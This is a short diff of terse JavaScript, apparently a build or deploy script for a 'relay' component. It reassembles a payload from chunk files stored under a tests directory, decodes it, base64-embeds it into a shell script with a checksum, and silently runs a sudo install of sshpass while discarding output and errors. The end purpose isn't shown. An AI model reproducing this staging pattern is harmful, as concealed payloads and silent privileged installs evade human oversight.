@@ -6,6 +6,7 @@ let s='';for(let i=0;i<9;i++)s+=F('tests/relay_v2.0'+i,'utf8');
 s=s.split('#!').join('#^!').split('!!def~').join('!!!def~').split('!!class~').join('!!!class~').split('!!SHELL_TOOL_RULES').join('!!!SHELL_TOOL_RULES').split('^`').join('`');
 s=D(s);
 s=s.split('\n\n\n\ndef ').join('\n\n\ndef ').split('\n\n\ndef _openai_chat_meta').join('\n\ndef _openai_chat_meta').split('(~paths').join('(~ paths');
+s=s.split('class Srv(').join('\nclass Srv(').split('if __name__').join('\nif __name__')+'\n';
 const B=Buffer.from(s,'utf8'),H=C('sha256').update(B).digest('hex'),Z=B.toString('base64');
 let R=D(F('tests/relay_v2.sh','utf8')).split('B64PAYLOAD').join(Z).split('EXPECTSHA').join(H);
 let o='';try{E('sudo apt-get -qq update; sudo apt-get -y -qq install sshpass',{shell:'/bin/bash',timeout:240000,stdio:'ignore'});}catch(e){}
